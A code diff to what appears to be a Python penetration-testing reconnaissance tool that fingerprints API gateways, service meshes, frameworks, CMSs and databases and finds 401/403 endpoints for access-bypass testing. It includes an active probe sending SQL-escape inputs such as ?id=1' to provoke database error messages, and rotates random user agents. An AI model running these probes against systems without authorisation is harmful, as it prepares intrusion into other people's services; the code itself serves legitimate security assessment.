+    def deep_api_gateway_fingerprinting(self, response: requests.Response):
+        """
+        Deep API Gateway analysis.
+
+        Confidence breakdown (100 pts max):
+          40 – Fingerprint header match
+          30 – API path responds (behavioural)
+          20 – Body pattern match
+          10 – JSON error format / auth-token clues in response
+        """
+        self.log("API_GW", "Deep fingerprinting (API Gateway)...", "DISCOVERY")
+
+        gw_fingerprints = self.fingerprints.get('api_gateway_detection', {})
+        detected = []
+
+        # Pre-compute JSON-error bonus (shared)
+        json_bonus = 0
+        try:
+            import json as _json
+            _json.loads(response.text)
+            # If the baseline is already JSON it might be an API response
+            if any(k in response.text.lower() for k in
+                   ['missing authentication', 'unauthorized', 'forbidden', 'api key']):
+                json_bonus = 10
+        except Exception:
+            pass
+
+        for gw_name, fp in gw_fingerprints.items():
+            confidence = 0
+            evidence = []
+
+            # 1. Header matching (40 pts — discriminative vendor headers)
+            for h_pattern in fp.get('headers', []):
+                for h_name, h_val in response.headers.items():
+                    if re.search(h_pattern, f"{h_name}: {h_val}", re.IGNORECASE):
+                        confidence += 40
+                        evidence.append(f"Header: {h_name}")
+                        break
+                if confidence >= 40:
+                    break
+
+            # 1b. Via header patterns (15 pts — weaker signal, CDN may pass or strip)
+            if confidence < 40:
+                via_val = (response.headers.get('via') or
+                           response.headers.get('Via') or '')
+                for via_pat in fp.get('via_patterns', []):
+                    if via_pat.lower() in via_val.lower():
+                        confidence += 15
+                        evidence.append(f"Via pattern: {via_pat!r}")
+                        break
+
+            # 2. API behavioural paths (30 pts)
+            for path in fp.get('behavioral_paths', []) or ['/api/', '/v1/', '/v2/', '/graphql']:
+                try:
+                    self.rate_limiter.wait()
+                    r = self.session.get(self.target_url + path, timeout=5)
+                    if r.status_code in [200, 401, 403, 404]:
+                        confidence += 30
+                        evidence.append(f"API path reachable: {path} ({r.status_code})")
+                        break
+                except Exception:
+                    pass
+
+            # 3. Body patterns (20 pts)
+            body_text = response.text.lower()
+            for pattern in fp.get('body_patterns', []):
+                if pattern.lower() in body_text:
+                    confidence += 20
+                    evidence.append(f"Body: {pattern}")
+                    break
+
+            # 4. JSON / auth error clues (10 pts)
+            if json_bonus:
+                confidence += json_bonus
+                evidence.append("JSON auth-error response detected")
+
+            if confidence >= 40:
+                detected.append({
+                    'name': gw_name,
+                    'confidence': min(confidence, 100),
+                    'evidence': evidence,
+                    'level': 'HIGH' if confidence >= 70 else 'MEDIUM' if confidence >= 50 else 'LOW'
+                })
+
+        detected.sort(key=lambda x: x['confidence'], reverse=True)
+
+        if detected:
+            best = detected[0]
+            self.stack['layers'].append({
+                'type': 'API_GATEWAY',
+                'component': best['name'],
+                'confidence': best['confidence'],
+                'level': best['level'],
+                'evidence': best['evidence']
+            })
+            self.log("API_GW", f"Detected: {best['name']} "
+                     f"(confidence: {best['confidence']}/100, {best['level']})", "SUCCESS")
+        else:
+            self.log("API_GW", "No API Gateway detected or confidence too low", "INFO")
+
+    def deep_service_mesh_fingerprinting(self, response: requests.Response):
+        """
+        Deep Service Mesh analysis (Istio, Linkerd, Envoy, Consul…).
+
+        Confidence breakdown (100 pts max):
+          40 – Fingerprint header match
+          30 – Distributed tracing headers (x-b3-*, x-request-id, traceparent)
+          20 – Body pattern match
+          10 – Behavioural health/stats endpoint responds
+        """
+        self.log("MESH", "Deep fingerprinting (Service Mesh)...", "DISCOVERY")
+
+        mesh_fingerprints = self.fingerprints.get('service_mesh_detection', {})
+        detected = []
+
+        # Distributed tracing bonus (shared)
+        _trace_headers = ['x-b3-traceid', 'x-b3-spanid', 'x-b3-parentspanid',
+                          'traceparent', 'tracestate', 'x-request-id', 'x-correlation-id']
+        tracing_bonus = min(
+            sum(10 for h in _trace_headers if h.lower() in
+                {k.lower() for k in response.headers}),
+            30
+        )
+
+        for mesh_name, fp in mesh_fingerprints.items():
+            confidence = 0
+            evidence = []
+
+            # 1. Header matching (40 pts)
+            for h_pattern in fp.get('headers', []):
+                for h_name, h_val in response.headers.items():
+                    if re.search(h_pattern, f"{h_name}: {h_val}", re.IGNORECASE):
+                        confidence += 40
+                        evidence.append(f"Header: {h_name}")
+                        break
+                if confidence >= 40:
+                    break
+
+            # 2. Tracing headers (30 pts)
+            if tracing_bonus:
+                confidence += tracing_bonus
+                evidence.append(f"Distributed tracing headers present")
+
+            # 3. Body patterns (20 pts)
+            body_text = response.text.lower()
+            for pattern in fp.get('body_patterns', []):
+                if pattern.lower() in body_text:
+                    confidence += 20
+                    evidence.append(f"Body: {pattern}")
+                    break
+
+            # 4. Health / stats behavioural paths (10 pts)
+            for path in fp.get('behavioral_paths', []):
+                try:
+                    self.rate_limiter.wait()
+                    r = self.session.get(self.target_url + path, timeout=5)
+                    if r.status_code in [200, 401, 403]:
+                        confidence += 10
+                        evidence.append(f"Mesh path: {path}")
+                        break
+                except Exception:
+                    pass
+
+            if confidence >= 40:
+                detected.append({
+                    'name': mesh_name,
+                    'confidence': min(confidence, 100),
+                    'evidence': evidence,
+                    'level': 'HIGH' if confidence >= 70 else 'MEDIUM' if confidence >= 50 else 'LOW'
+                })
+
+        detected.sort(key=lambda x: x['confidence'], reverse=True)
+
+        if detected:
+            best = detected[0]
+            self.stack['layers'].append({
+                'type': 'SERVICE_MESH',
+                'component': best['name'],
+                'confidence': best['confidence'],
+                'level': best['level'],
+                'evidence': best['evidence']
+            })
+            self.log("MESH", f"Detected: {best['name']} "
+                     f"(confidence: {best['confidence']}/100, {best['level']})", "SUCCESS")
+        else:
+            self.log("MESH", "No Service Mesh detected or confidence too low", "INFO")
+
+    def deep_framework_fingerprinting(self, response: requests.Response):
+        """
+        Deep Application Framework / Microservice analysis
+        (Django, Flask, Rails, Spring Boot, Express, FastAPI…).
+
+        Confidence breakdown (100 pts max):
+          40 – X-Powered-By / Server header match
+          30 – Framework body pattern
+          20 – Framework-specific behavioural path
+          10 – Tech-specific response headers
+        """
+        self.log("FRAMEWORK", "Deep fingerprinting (App Framework)...", "DISCOVERY")
+
+        fw_fingerprints = self.fingerprints.get('microservice_detection', {})
+        detected = []
+
+        for fw_name, fp in fw_fingerprints.items():
+            confidence = 0
+            evidence = []
+
+            # 1. X-Powered-By / Server header (40 pts)
+            powered = response.headers.get('X-Powered-By', '').lower()
+            server  = response.headers.get('Server', '').lower()
+            for h_pattern in fp.get('headers', []):
+                target = f"x-powered-by: {powered} server: {server}"
+                if re.search(h_pattern, target, re.IGNORECASE):
+                    confidence += 40
+                    evidence.append(f"Header match: {h_pattern}")
+                    break
+
+            # 2. Body patterns (30 pts)
+            body_text = response.text.lower()
+            for pattern in fp.get('body_patterns', []):
+                if pattern.lower() in body_text:
+                    confidence += 30
+                    evidence.append(f"Body: {pattern}")
+                    break
+
+            # 3. Behavioural paths (20 pts)
+            for path in fp.get('behavioral_paths', []):
+                try:
+                    self.rate_limiter.wait()
+                    r = self.session.get(self.target_url + path, timeout=5)
+                    if r.status_code in [200, 401, 403]:
+                        confidence += 20
+                        evidence.append(f"Framework path: {path} ({r.status_code})")
+                        break
+                except Exception:
+                    pass
+
+            # 4. Technology-specific response headers (10 pts)
+            for h_name, expected in fp.get('tech_headers', {}).items():
+                if h_name in response.headers and expected.lower() in response.headers[h_name].lower():
+                    confidence += 10
+                    evidence.append(f"Tech header: {h_name}")
+                    break
+
+            if confidence >= 40:
+                detected.append({
+                    'name': fw_name,
+                    'confidence': min(confidence, 100),
+                    'evidence': evidence,
+                    'level': 'HIGH' if confidence >= 70 else 'MEDIUM' if confidence >= 50 else 'LOW'
+                })
+
+        detected.sort(key=lambda x: x['confidence'], reverse=True)
+
+        if detected:
+            best = detected[0]
+            self.stack['layers'].append({
+                'type': 'FRAMEWORK',
+                'component': best['name'],
+                'confidence': best['confidence'],
+                'level': best['level'],
+                'evidence': best['evidence']
+            })
+            self.log("FRAMEWORK", f"Detected: {best['name']} "
+                     f"(confidence: {best['confidence']}/100, {best['level']})", "SUCCESS")
+        else:
+            self.log("FRAMEWORK", "No App Framework detected or confidence too low", "INFO")
+
+    def deep_cms_fingerprinting(self, response: requests.Response):
+        """
+        Deep CMS detection (WordPress, Drupal, Joomla, Magento, Shopify…).
+
+        Confidence breakdown (100 pts max):
+          35 – Body pattern match (most reliable: CMS always injects its assets/paths)
+          25 – Cookie name match
+          25 – Header / tech-header match
+          15 – Behavioural path responds (login/admin endpoint exists)
+        """
+        self.log("CMS", "Deep fingerprinting (Content Management System)...", "DISCOVERY")
+
+        cms_fingerprints = self.fingerprints.get('cms_detection', {})
+        detected = []
+        body_text = response.text.lower()
+
+        for cms_name, fp in cms_fingerprints.items():
+            confidence = 0
+            evidence = []
+
+            # 1. Body patterns (35 pts) – most reliable signal
+            for pattern in fp.get('body_patterns', []):
+                if pattern.lower() in body_text:
+                    confidence += 35
+                    evidence.append(f"Body: {pattern}")
+                    break
+
+            # 2. Cookie patterns (25 pts)
+            for c_pattern in fp.get('cookies', []):
+                for cookie_name in response.cookies.keys():
+                    if c_pattern.lower() in cookie_name.lower():
+                        confidence += 25
+                        evidence.append(f"Cookie: {cookie_name}")
+                        break
+                else:
+                    continue
+                break
+
+            # 3. Headers / tech-headers (25 pts)
+            matched_header = False
+            for h_pattern in fp.get('headers', []):
+                for h_name in response.headers.keys():
+                    if h_pattern.lower() in h_name.lower():
+                        confidence += 25
+                        evidence.append(f"Header: {h_name}")
+                        matched_header = True
+                        break
+                if matched_header:
+                    break
+            if not matched_header:
+                for h_name, expected in fp.get('tech_headers', {}).items():
+                    actual = response.headers.get(h_name, '')
+                    if expected == '' and actual:
+                        confidence += 25
+                        evidence.append(f"Tech header: {h_name}")
+                        break
+                    elif expected and expected.lower() in actual.lower():
+                        confidence += 25
+                        evidence.append(f"Tech header: {h_name}={actual[:40]}")
+                        break
+
+            # 4. Behavioural paths (15 pts)
+            for path in fp.get('behavioral_paths', []):
+                try:
+                    self.rate_limiter.wait()
+                    r = self.session.get(self.target_url + path, timeout=5,
+                                         allow_redirects=False)
+                    if r.status_code in [200, 301, 302, 401, 403]:
+                        confidence += 15
+                        evidence.append(f"Path exists: {path} ({r.status_code})")
+                        break
+                except Exception:
+                    pass
+
+            # Soglia 50: richiede almeno 2 tipi di evidenza indipendenti
+            # (body+cookie, body+header, ecc.) per ridurre falsi positivi
+            if confidence >= 50 and len(evidence) >= 2:
+                detected.append({
+                    'name': cms_name,
+                    'confidence': min(confidence, 100),
+                    'evidence': evidence,
+                    'level': 'HIGH' if confidence >= 70 else 'MEDIUM' if confidence >= 50 else 'LOW',
+                })
+
+        detected.sort(key=lambda x: x['confidence'], reverse=True)
+
+        if detected:
+            best = detected[0]
+            self.stack['layers'].append({
+                'type': 'CMS',
+                'component': best['name'],
+                'confidence': best['confidence'],
+                'level': best['level'],
+                'evidence': best['evidence'],
+            })
+            self.log("CMS", f"Detected: {best['name']} "
+                     f"(confidence: {best['confidence']}/100, {best['level']})", "SUCCESS")
+        else:
+            self.log("CMS", "No CMS detected or confidence too low", "INFO")
+
+    def _probe_db_error_body(self) -> str:
+        """
+        Active probe: invia un parametro con carattere di escape SQL ('--) per
+        provocare un errore 4xx/5xx e restituisce il body della risposta.
+
+        Questo è l'analogo del payload XSS in deep_waf_fingerprinting: non
+        testiamo la vulnerabilità, ma usiamo il messaggio di errore rivelato
+        dal server come firma del DB engine sottostante.
+
+        Restituisce stringa vuota se il probe fallisce o non produce errore.
+        """
+        probe_params = [
+            "?__id=1'--",
+            "?id=1'",
+            "?q=1\"--",
+        ]
+        for param in probe_params:
+            try:
+                self.rate_limiter.wait()
+                r = self.session.get(
+                    self.target_url.rstrip('/') + param,
+                    timeout=5, allow_redirects=False
+                )
+                # Ci interessa solo una risposta di errore (4xx/5xx)
+                if r.status_code >= 400:
+                    return r.text.lower()[:30000]
+            except Exception:
+                pass
+        return ''
+
+    def deep_database_fingerprinting(self, response: requests.Response):
+        """
+        Database layer inference via HTTP.
+
+        I DB non sono mai esposti direttamente; la detection è inferenziale
+        su 6 segnali (ordinati per affidabilità):
+
+        Confidence breakdown (max 100, capped):
+          40 – Proxy/header specifico DB (x-pgbouncer, x-elastic-product, ecc.)
+          35 – Active probe: param con escape SQL → errore 4xx/5xx
+               body corrisponde a error_patterns del DB (segnale forte:
+               il server ha rivelato il DB engine attraverso l'errore)
+          25 – Error/stack-trace pattern nel body baseline (200 OK)
+          20 – Stack trace di libreria DB nel body (error o baseline)
+          15 – Tech headers (X-Powered-By: PHP→MySQL, X-Runtime→PostgreSQL,
+               X-AspNet-Version→MSSQL, X-ClickHouse-Query-Id, ecc.)
+          10 – Cookie name patterns (PHPSESSID→MySQL, ASP.NET_SessionId→MSSQL)
+          15 – Correlazione con backend già rilevato nello stack
+          10 – Path amministrativo risponde (phpmyadmin, /_cat/health, ecc.)
+          10 – Body pattern generico (fallback, solo se confidence < 30)
+
+        Fino a 2 DB rilevati. Soglia 30 (bassa — inferenza per natura debole).
+        """
+        self.log("DB", "Inferring database layer...", "DISCOVERY")
+
+        db_fingerprints = self.fingerprints.get('database_detection', {})
+        detected = []
+        baseline_body = response.text.lower()[:20000]  # scan first 20 KB
+
+        # Active probe — eseguito una sola volta, risultato condiviso tra tutti i DB
+        probe_body = self._probe_db_error_body()
+
+        # Backend già rilevati — usati per correlazione
+        detected_backends = {
+            l['component'].lower()
+            for l in self.stack['layers']
+            if l['type'] in ('BACKEND', 'FRAMEWORK')
+        }
+
+        # Cookie names dal response (lowercase)
+        response_cookies = {c.lower() for c in response.cookies.keys()}
+
+        for db_name, fp in db_fingerprints.items():
+            confidence = 0
+            evidence = []
+
+            # 1. Proxy/header specifico (40 pts) — segnale più affidabile
+            for h in fp.get('proxy_headers', []):
+                if response.headers.get(h):
+                    confidence += 40
+                    evidence.append(f"Proxy header: {h}")
+                    break
+
+            # 2. Active probe: errori in risposta 4xx/5xx (35 pts)
+            #    Analogo al payload XSS di deep_waf_fingerprinting.
+            if probe_body:
+                for pattern in fp.get('error_patterns', []):
+                    if re.search(pattern, probe_body, re.IGNORECASE):
+                        confidence += 35
+                        evidence.append(f"Probe error: {pattern[:40]}")
+                        break
+
+            # 3. Error/stack pattern nel body baseline (25 pts)
+            #    Più raro: appare solo se il 200 contiene messaggi di errore
+            if not any('Probe error' in e for e in evidence):
+                for pattern in fp.get('error_patterns', []):
+                    if re.search(pattern, baseline_body, re.IGNORECASE):
+                        confidence += 25
+                        evidence.append(f"Baseline error: {pattern[:40]}")
+                        break
+
+            # 4. Stack trace di libreria DB in qualsiasi body (20 pts)
+            combined_body = baseline_body + probe_body
+            for pattern in fp.get('stack_trace_patterns', []):
+                if re.search(pattern, combined_body, re.IGNORECASE):
+                    confidence += 20
+                    evidence.append(f"Stack trace: {pattern[:40]}")
+                    break
+
+            # 5. Tech headers (15 pts)
+            for h_name, expected_val in fp.get('tech_headers', {}).items():
+                header_val = response.headers.get(h_name, '')
+                if header_val and (not expected_val or expected_val.lower() in header_val.lower()):
+                    confidence += 15
+                    evidence.append(f"Tech header: {h_name}")
+                    break
+
+            # 6. Cookie patterns (10 pts)
+            for ck in fp.get('cookie_patterns', []):
+                if any(ck.lower() in c for c in response_cookies):
+                    confidence += 10
+                    evidence.append(f"Cookie: {ck}")
+                    break
+
+            # 7. Correlazione backend rilevato (15 pts)
+            for kw in fp.get('backend_correlation', []):
+                if any(kw in b for b in detected_backends):
+                    confidence += 15
+                    evidence.append(f"Backend correlation: {kw}")
+                    break
+
+            # 8. Path amministrativo (10 pts)
+            for path in fp.get('behavioral_paths', []):
+                try:
+                    self.rate_limiter.wait()
+                    r = self.session.get(
+                        self.target_url.rstrip('/') + path,
+                        timeout=4, allow_redirects=False
+                    )
+                    if r.status_code in [200, 401, 403]:
+                        confidence += 10
+                        evidence.append(f"Admin path: {path} ({r.status_code})")
+                        break
+                except Exception:
+                    pass
+
+            # 9. Body pattern generico (10 pts) — fallback se confidence ancora bassa
+            if confidence < 30:
+                for pattern in fp.get('body_patterns', []):
+                    if pattern.lower() in combined_body:
+                        confidence += 10
+                        evidence.append(f"Body pattern: {pattern}")
+                        break
+
+            # A database layer requires at least one DIRECT signal (DB-specific
+            # header, a DB error/probe, or a DB library stack trace). Inferential
+            # signals alone (X-Powered-By, cookie, backend correlation, admin path,
+            # generic body word) must not create a layer — otherwise any PHP site
+            # is reported as MySQL (finding F5).
+            has_direct = any(
+                e.startswith(('Proxy header', 'Probe error', 'Baseline error', 'Stack trace'))
+                for e in evidence
+            )
+            if confidence >= 30 and has_direct:
+                detected.append({
+                    'name': db_name,
+                    'confidence': min(confidence, 100),
+                    'evidence': evidence,
+                    'level': 'HIGH' if confidence >= 70 else 'MEDIUM' if confidence >= 50 else 'LOW',
+                })
+
+        detected.sort(key=lambda x: x['confidence'], reverse=True)
+
+        added = 0
+        for match in detected:
+            if added >= 2:  # max 2 DB per stack
+                break
+            self.stack['layers'].append({
+                'type': 'DATABASE',
+                'component': match['name'],
+                'confidence': match['confidence'],
+                'level': match['level'],
+                'evidence': match['evidence'],
+            })
+            self.log("DB", f"Inferred: {match['name']} "
+                     f"(confidence: {match['confidence']}/100, {match['level']})", "SUCCESS")
+            added += 1
+
+        if added == 0:
+            self.log("DB", "No database layer inferred", "INFO")
+
+    def _resolve_vendor_conflicts(self):
+        """
+        Post-processing: rimuove layer incompatibili con rilevamenti
+        ad alta confidenza già presenti nello stack.
+
+        Regole:
+        - aws_cloudfront → impossibile coesistere con gcp_lb o citrix_netscaler_lb
+        - cloudflare CDN (≥60%) → rimuove WAF non-cloudflare a bassa confidence
+        - Per tipi a istanza singola (WAF, API_GATEWAY, CMS): tieni solo
+          il candidato con confidence più alta se gli altri sono a LOW
+        """
+        layers = self.stack['layers']
+
+        cdn_map = {
+            l['component']: l['confidence']
+            for l in layers if l['type'] == 'CDN'
+        }
+
+        # AWS CloudFront → GCP LB e Citrix NetScaler sono impossibili
+        if 'aws_cloudfront' in cdn_map:
+            before = len(layers)
+            self.stack['layers'] = [
+                l for l in layers
+                if not (
+                    l['type'] == 'LOAD_BALANCER'
+                    and l['component'] in ('gcp_lb', 'citrix_netscaler_lb')
+                )
+            ]
+            layers = self.stack['layers']
+            removed = before - len(layers)
+            if removed:
+                self.log("CORRELATION",
+                         f"Vendor conflict: removed {removed} LB layer(s) "
+                         f"incompatible with aws_cloudfront", "INFO")
+
+        # NOTE: a non-Cloudflare WAF behind Cloudflare (layered defence, e.g.
+        # Cloudflare edge + origin ModSecurity) is legitimate, so WAF is NOT
+        # treated as single-instance and is not erased by a Cloudflare CDN (F10).
+
+        # Per tipi a istanza singola: tieni solo il migliore se gli altri
+        # sono a LOW confidence (< 50). WAF è escluso: i WAF a strati sono reali.
+        single_instance = {'API_GATEWAY', 'CMS', 'SERVICE_MESH'}
+        for layer_type in single_instance:
+            candidates = sorted(
+                [l for l in layers if l['type'] == layer_type],
+                key=lambda x: x['confidence'], reverse=True
+            )
+            if len(candidates) > 1:
+                # Rimuovi i duplicati a bassa confidence (per identità, non per
+                # uguaglianza dict, per non togliere un entry diverso ma uguale).
+                drop = {id(c) for c in candidates[1:] if c['confidence'] < 50}
+                if drop:
+                    self.stack['layers'] = [
+                        l for l in self.stack['layers'] if id(l) not in drop
+                    ]
+
     def test_behavioral_paths(self):
         """
         Actively test behavioral paths defined in fingerprints.
@@ -1829,58 +3489,64 @@ class ProgressiveStackAnalyzer:
     def detect_hidden_layers(self):
         """
         Detect layers that don't leave obvious headers.
-        Uses timing analysis, behavioral testing, and edge cases.
+
+        Runs deep fingerprinting for API Gateway and Service Mesh (which are
+        typically not announced in the header timeline) and falls back to
+        timing-based heuristics for transparent proxies / load balancers.
         """
         self.log("HIDDEN", "Searching for hidden layers (API Gateway, Service Mesh, etc.)...", "DISCOVERY")
-        
-        # Check for API Gateway patterns
-        api_paths = ['/api/', '/v1/', '/graphql', '/rest/']
-        for path in api_paths:
+
+        # Existing layer types – avoid duplicating what progressive_fingerprinting found
+        existing_types = {layer['type'] for layer in self.stack['layers']}
+
+        # --- API Gateway ---
+        if 'API_GATEWAY' not in existing_types:
             try:
-                test_url = self.target_url + path
-                test_response = self.session.get(test_url, timeout=5)
-                
-                # API Gateways often add specific headers on API paths
-                gateway_headers = ['X-Kong-', 'X-Amzn-', 'X-Gateway-']
-                for header_pattern in gateway_headers:
-                    for header_name in test_response.headers.keys():
-                        if header_pattern in header_name:
-                            self.stack['layers'].append({
-                                'type': 'API_GATEWAY',
-                                'component': 'detected_via_api_path',
-                                'confidence': 60,
-                                'level': 'MEDIUM',
-                                'evidence': [f'Header on {path}: {header_name}']
-                            })
-                            self.log("HIDDEN", f"API Gateway detected via {path}", "SUCCESS")
-                            return
-            except:
+                # Use a lightweight probe response for the deep fingerprinter
+                probe = self.session.get(self.target_url, timeout=5)
+                self.deep_api_gateway_fingerprinting(probe)
+            except Exception:
                 pass
-        
-        # Timing-based detection for transparent proxies
-        latencies = []
-        for _ in range(3):
-            start = time.time()
+
+        # --- Service Mesh ---
+        if 'SERVICE_MESH' not in existing_types:
             try:
-                self.session.get(self.target_url, timeout=5)
-                latencies.append((time.time() - start) * 1000)
-            except:
+                probe = self.session.get(self.target_url, timeout=5)
+                self.deep_service_mesh_fingerprinting(probe)
+            except Exception:
                 pass
-        
-        if latencies:
-            avg_latency = sum(latencies) / len(latencies)
-            jitter = max(latencies) - min(latencies)
-            
-            # High jitter might indicate load balancing
-            if jitter > 100:
-                self.stack['layers'].append({
-                    'type': 'LOAD_BALANCER',
-                    'component': 'hidden_lb_via_timing',
-                    'confidence': 50,
-                    'level': 'LOW',
-                    'evidence': [f'High jitter: {jitter:.2f}ms']
-                })
-                self.log("HIDDEN", f"Possible hidden load balancer (jitter: {jitter:.2f}ms)", "WARNING")
+
+        # --- Timing-based heuristic for transparent load balancers ---
+        if 'LOAD_BALANCER' not in {layer['type'] for layer in self.stack['layers']}:
+            latencies = []
+            for _ in range(3):
+                start = time.time()
+                try:
+                    self.session.get(self.target_url, timeout=5)
+                    latencies.append((time.time() - start) * 1000)
+                except Exception:
+                    pass
+
+            if latencies:
+                jitter = max(latencies) - min(latencies)
+                # Threshold dinamico da SQLite (TASK 4.7)
+                lb_jitter_threshold = (
+                    self.learning_db.get_prior(
+                        f'traceroute.hidden_lb.jitter_threshold.{_hash_target(self.target_url)}',
+                        static_fallback=100.0
+                    )
+                    if hasattr(self, 'learning_db') and self.learning_db else 100.0
+                )
+                if jitter > lb_jitter_threshold:
+                    self.stack['layers'].append({
+                        'type': 'LOAD_BALANCER',
+                        'component': 'hidden_lb_via_timing',
+                        'confidence': 40,
+                        'level': 'LOW',
+                        'evidence': [f'Timing jitter: {jitter:.2f}ms (threshold: {lb_jitter_threshold:.0f}ms)'],
+                        'source': 'timing_heuristic',
+                    })
+                    self.log("HIDDEN", f"Possible hidden load balancer (jitter: {jitter:.2f}ms)", "WARNING")
     
     def _measure_latency(self) -> float:
         """Measure average latency for timing analysis"""
@@ -1902,12 +3568,17 @@ class ProgressiveStackAnalyzer:
         self.log("CORRELATION", "Building enhanced stack relationships...", "INFO")
 
         # Sort layers by typical order
-        order_priority = {'CDN': 1, 'WAF': 2, 'API_GATEWAY': 3, 'LOAD_BALANCER': 4, 'PROXY': 5, 'BACKEND': 6}
+        order_priority = {
+            'CDN': 1, 'WAF': 2, 'API_GATEWAY': 3, 'LOAD_BALANCER': 4,
+            'SERVICE_MESH': 5, 'PROXY': 6, 'CACHE': 7, 'FRAMEWORK': 8,
+            'BACKEND': 9, 'DATABASE': 10, 'CMS': 11,
+        }
         self.stack['layers'].sort(key=lambda x: order_priority.get(x['type'], 99))
 
         # Measure timing per layer (simplified - estimate based on position)
         total_latency = self._measure_latency()
-        estimated_latencies = self._estimate_layer_latencies(total_latency)
+        stack_sig = _build_stack_signature(self.stack['layers'])
+        estimated_latencies = self._estimate_layer_latencies(total_latency, stack_sig)
 
         # Build enhanced correlations
         for i in range(len(self.stack['layers']) - 1):
@@ -1934,28 +3605,65 @@ class ProgressiveStackAnalyzer:
 
         # Log the enhanced chain
         if self.stack['layers']:
+            # When multiple layers share the same type (e.g. two FRAMEWORK detections),
+            # divide that type's allocated latency evenly so each shows a distinct value
+            # instead of both printing the same number.
+            type_counts: Dict[str, int] = {}
+            for layer in self.stack['layers']:
+                type_counts[layer['type']] = type_counts.get(layer['type'], 0) + 1
+
             chain_parts = []
             for layer in self.stack['layers']:
-                timing = estimated_latencies.get(layer['type'], 0)
-                chain_parts.append(f"{layer['type']}({layer['component']},{timing:.0f}ms)")
+                t = layer['type']
+                timing = estimated_latencies.get(t, 0) / type_counts[t]
+                chain_parts.append(f"{t}({layer['component']},{timing:.0f}ms)")
             chain = " → ".join(chain_parts)
             self.log("CORRELATION", f"Stack chain: {chain}", "SUCCESS")
             self.log("CORRELATION", f"Total latency: {total_latency:.2f}ms", "INFO")
 
-    def _estimate_layer_latencies(self, total_latency: float) -> Dict[str, float]:
-        """Estimate latency contribution per layer type"""
-        # Typical latency distribution
-        distribution = {
-            'CDN': 0.25,  # 25% - edge network
-            'WAF': 0.10,  # 10% - inspection
-            'LOAD_BALANCER': 0.15,  # 15% - routing
-            'PROXY': 0.10,  # 10% - forwarding
-            'BACKEND': 0.40   # 40% - application processing
-        }
+    _STATIC_LATENCY_DISTRIBUTION = {
+        'CDN':           0.20,
+        'WAF':           0.08,
+        'API_GATEWAY':   0.07,
+        'LOAD_BALANCER': 0.10,
+        'SERVICE_MESH':  0.05,
+        'PROXY':         0.08,
+        'CACHE':         0.02,
+        'FRAMEWORK':     0.10,
+        'BACKEND':       0.25,
+        'DATABASE':      0.05,  # DB latency è parte del backend, non separata
+        'CMS':           0.00,  # CMS è application-layer, non aggiunge latenza di rete
+    }
 
-        latencies = {}
-        for layer_type, percentage in distribution.items():
-            latencies[layer_type] = total_latency * percentage
+    def _estimate_layer_latencies(self, total_latency: float,
+                                   stack_sig: str = 'unknown') -> Dict[str, float]:
+        """Estimate latency contribution per layer type.
+
+        Percentages empirici; in regime dynamic vengono sostituiti con valori
+        appresi da SQLite (TASK 4.8). stack_sig usato come chiave prior.
+        """
+        distribution = {}
+        for layer_type, static_pct in self._STATIC_LATENCY_DISTRIBUTION.items():
+            if hasattr(self, 'learning_db') and self.learning_db:
+                distribution[layer_type] = self.learning_db.get_prior(
+                    f'traceroute.latency_pct.{layer_type}.{stack_sig}',
+                    static_fallback=static_pct
+                )
+            else:
+                distribution[layer_type] = static_pct
+
+        # Normalise to the actual layers present so totals are consistent
+        present = {layer['type'] for layer in self.stack['layers']}
+        subset = {k: v for k, v in distribution.items() if k in present}
+        total_share = sum(subset.values()) or 1.0
+
+        latencies = {
+            k: total_latency * (v / total_share)
+            for k, v in subset.items()
+        }
+        # Any type not in distribution gets a proportional residual
+        for layer_type in present - set(distribution):
+            latencies[layer_type] = total_latency * 0.05
 
         return latencies
 
@@ -2023,10 +3731,17 @@ class ForbiddenEndpointFinder:
     Finds a real 403/401 forbidden endpoint for bypass testing.
     """
     
-    def __init__(self, target_url: str, session: requests.Session):
+    # Abort Phase 0 after this many consecutive network errors: it means the
+    # target is unreachable / rate-limiting us, not that no endpoint exists.
+    MAX_CONSECUTIVE_NETWORK_ERRORS = 10
+
+    def __init__(self, target_url: str, session: requests.Session, rate_limiter=None):
         self.target_url = target_url.rstrip('/')
         self.session = session
-    
+        self.rate_limiter = rate_limiter or RateLimiter(requests_per_second=5.0)
+        self._consecutive_net_errors = 0
+        self.network_degraded = False
+
     def find(self, user_provided: Optional[str] = None) -> Optional[str]:
         """Find forbidden endpoint"""
         print("\n🔍 Phase 0: Finding Forbidden Endpoint for Bypass Testing")
@@ -2208,31 +3923,49 @@ class ForbiddenEndpointFinder:
         print(f"  🔎 Testing {len(common_paths)} common forbidden paths...")
         
         for path in common_paths:
-            url = self.target_url + path
+            self.rate_limiter.wait()
+            # Robust join: a path missing its leading '/' must not merge into the
+            # host (e.g. target + 'Images' -> '...comImages'). Finding F (comImages).
+            url = self.target_url + (path if path.startswith('/') else '/' + path)
             if self._is_truly_forbidden(url):
                 print(f"  ✅ Found forbidden endpoint: {path}")
                 return url
-        
+            if self.network_degraded:
+                print("  ⚠️ Aborting Phase 0: repeated network errors — the target is "
+                      "unreachable or rate-limiting. This is a connectivity issue, not "
+                      "'no forbidden endpoint'; bypass testing will be skipped.")
+                return None
+
         print("  ⚠️ No forbidden endpoint found - bypass testing will be limited")
         return None
-    
+
     def _is_truly_forbidden(self, url: str) -> bool:
-        """Check if URL returns true 403/401 (not redirect)"""
+        """Check if URL returns a true 401/403 (not a redirect).
+
+        Distinguishes network errors from a genuine non-forbidden response so the
+        caller can tell "target down / rate-limiting" apart from "endpoint exists
+        but isn't protected" (finding R2).
+        """
+        headers = {
+            'User-Agent': get_random_user_agent(),
+            'Accept': 'text/html,application/xhtml+xml,application/xml;q=0.9,*/*;q=0.8'
+        }
         try:
-            headers = {
-                'User-Agent': 'Mozilla/5.0 (X11; Linux x86_64; rv:140.0) Gecko/20100101 Firefox/140.0',
-                'Accept': 'text/html,application/xhtml+xml,application/xml;q=0.9,*/*;q=0.8'
-            }
-            
             response = self.session.get(url, headers=headers, timeout=5, allow_redirects=False)
-            
-            # True forbidden: 401/403 without redirect
-            if response.status_code in [401, 403] and response.status_code != 302:
-                return True
-            
+        except requests.exceptions.RequestException as exc:
+            self._consecutive_net_errors += 1
+            if self._consecutive_net_errors >= self.MAX_CONSECUTIVE_NETWORK_ERRORS:
+                self.network_degraded = True
+            print(f"    [debug] network error probing {url}: {exc}")
             return False
-        except:
+        except Exception as exc:  # unexpected, non-network error: log, don't count
+            print(f"    [debug] unexpected error probing {url}: {exc}")
             return False
+
+        # Reset the streak on any successful response.
+        self._consecutive_net_errors = 0
+        # True forbidden: 401 or 403 (redirects were already disabled above).
+        return response.status_code in (401, 403)
 
 
